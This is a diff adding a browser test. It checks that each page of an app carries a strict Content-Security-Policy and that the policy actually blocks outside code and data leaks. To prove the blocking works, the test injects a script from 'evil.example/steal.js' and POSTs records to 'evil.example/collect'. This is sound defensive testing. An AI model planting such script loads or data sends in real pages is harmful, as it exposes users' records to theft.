@@ -1784,6 +1784,63 @@ const minsAgo = m => new Date(new Date(NOW).getTime() - m * 60000).toISOString()
     noErrors(s.errs); await s.close();
   });
 
+  /* 53. The page safety list (Content-Security-Policy, To Rock Solid summit-csp, CN-228, Dec 6, 2026).
+         Every page names the only places it may load code from and send data to, so a script
+         slipped in from outside can't run or send records anywhere. Fails if a page has no list,
+         if the list lets code or data go anywhere else, or if the page itself trips it. */
+  await check('Every page has its safety list (Content-Security-Policy) and keeps to it', async () => {
+    const RELAY = 'https://rgvdi67cg27o5kcmiytcqbqnrm0hmztx.lambda-url.us-east-1.on.aws';
+    const FLOWS = ['https://*.environment.api.powerplatform.com', 'https://*.logic.azure.com'];
+    const bad = [];
+    const pages = fs.readdirSync(ROOT).filter(f => f.endsWith('.html'));
+    for (const f of pages) {
+      const html = fs.readFileSync(path.join(ROOT, f), 'utf8');
+      const head = (html.match(/<head>([\s\S]*?)<\/head>/i) || [])[1] || '';
+      const metas = head.match(/<meta http-equiv="Content-Security-Policy" content="([^"]+)">/gi) || [];
+      if (metas.length !== 1) { bad.push(f + ': ' + (metas.length ? 'more than one safety list' : 'no safety list (Content-Security-Policy)')); continue; }
+      /* before anything it governs: nothing but the charset line comes first */
+      const first = head.search(/<script|<link|<style/i);
+      if (first !== -1 && first < head.indexOf(metas[0])) bad.push(f + ': the safety list comes after a script, style or link');
+      const pol = {}; metas[0].match(/content="([^"]+)"/)[1].split(';').map(x => x.trim()).filter(Boolean)
+        .forEach(d => { const [k, ...v] = d.split(/\s+/); pol[k] = v; });
+      if ((pol['default-src'] || []).join(' ') !== "'self'") bad.push(f + ": default-src is not 'self'");
+      const scr = pol['script-src'] || [];
+      if (!scr.length) bad.push(f + ': no script-src');
+      if (scr.some(v => v === '*' || v === 'https:' || v === 'http:' || v === 'data:' || v === "'unsafe-eval'")) bad.push(f + ': script-src lets code come from anywhere: ' + scr.join(' '));
+      const allowed = ["'self'", ...(f === 'index.html' ? [RELAY] : FLOWS)];
+      const con = pol['connect-src'] || [];
+      if (!con.length) bad.push(f + ': no connect-src');
+      const extra = con.filter(v => !allowed.includes(v));
+      if (extra.length) bad.push(f + ': connect-src lets data go somewhere not on the list: ' + extra.join(' '));
+      if (!pol['base-uri'] || !pol['object-src'] || !pol['form-action']) bad.push(f + ': base-uri, object-src or form-action missing');
+    }
+    /* the main page keeps to its own list: every tab opens with nothing refused, and an
+       outside script or a send to an outside place is refused */
+    const s = await open(opts());
+    for (const tab of ['ros', 'grid', 'gs', 'wk', 'people', 'reg', 'specs', 'resume', 'trunk', 'help']) {
+      await s.page.evaluate(t => window.__hqGo(t), tab); await s.page.waitForTimeout(800);
+    }
+    if (s.csp.length) bad.push('index.html: the page tripped its own safety list:\n' + s.csp.join('\n'));
+    const refused = await s.page.evaluate(async () => {
+      const seen = [];
+      document.addEventListener('securitypolicyviolation', e => seen.push(e.effectiveDirective + ' ' + e.blockedURI));
+      const sc = document.createElement('script'); sc.src = 'https://evil.example/steal.js'; document.head.appendChild(sc);
+      try { await fetch('https://evil.example/collect', { method: 'POST', body: 'records' }); } catch (e) {}
+      await new Promise(r => setTimeout(r, 300));
+      return seen;
+    });
+    if (!refused.some(x => /^script-src/.test(x) && /evil\.example/.test(x))) bad.push('index.html: an outside script was not refused');
+    if (!refused.some(x => /^connect-src/.test(x) && /evil\.example/.test(x))) bad.push('index.html: sending to an outside place was not refused');
+    noErrors(s.errs); await s.close();
+    /* each public form opens with nothing refused */
+    for (const f of pages.filter(f => f !== 'index.html')) {
+      const t = await open(opts({ file: path.join(ROOT, f), settle: 1500 }));
+      if (t.csp.length) bad.push(f + ': the page tripped its own safety list:\n' + t.csp.join('\n'));
+      await t.close();
+    }
+    expect(!bad.length, bad.join('\n'));
+  });
+
   await browser.close();
   const failed = results.filter(r => !r.ok);
   console.log('\n' + (results.length - failed.length) + ' of ' + results.length + ' checks passed.');
